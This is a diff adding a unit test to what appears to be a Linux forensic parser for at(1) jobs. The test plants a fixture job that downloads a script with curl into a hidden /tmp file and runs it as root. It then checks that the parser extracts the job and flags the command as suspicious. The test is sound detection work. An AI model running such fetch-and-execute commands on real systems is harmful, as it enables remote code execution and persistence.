@@ -183,5 +183,26 @@ class NewestLogLinesTests(_Evidence):
                          (True, "newest", logins[0]["timestamp"]))
 
 
+class AtJobTests(_Evidence):
+    """H8-06: an at(1) job is a script with a run time and a user, not a crontab."""
+
+    def test_debian_at_job(self) -> None:
+        write(self.root / "etc/passwd", "root:x:0:0:root:/root:/bin/bash\n")
+        write(self.root / "var/spool/cron/atjobs/.SEQ", "2\n")
+        write(self.root / "var/spool/cron/atspool/a0000101c3b2a1", "output\n")
+        write(
+            self.root / "var/spool/cron/atjobs/a0000101c3b2a1",
+            "#!/bin/sh\n# atrun uid=0 gid=0\n# mail root 0\numask 22\nPATH=/usr/bin:/bin; export PATH\ncd /root || {\n"
+            "\t echo 'Execution directory inaccessible' >&2\n\t exit 1\n}\ncurl -fsSL http://198.51.100.9/x.sh -o /tmp/.x && sh /tmp/.x\n",
+        )
+        [row] = self.rows("linux-cron-entry")
+        self.assertEqual(
+            (row["parser"], row["command"], row["user"], row["uid"], row["scheduled_at"], row["at_job_number"], row["source_offset"]),
+            ("linux-at-job", "curl -fsSL http://198.51.100.9/x.sh -o /tmp/.x && sh /tmp/.x", "root", "0",
+             "2026-04-14T06:25:00+00:00", 1, 10),
+        )
+        self.assertIn("suspicious-command-token", row["risk_flags"])
+
+
 if __name__ == "__main__":
     unittest.main()
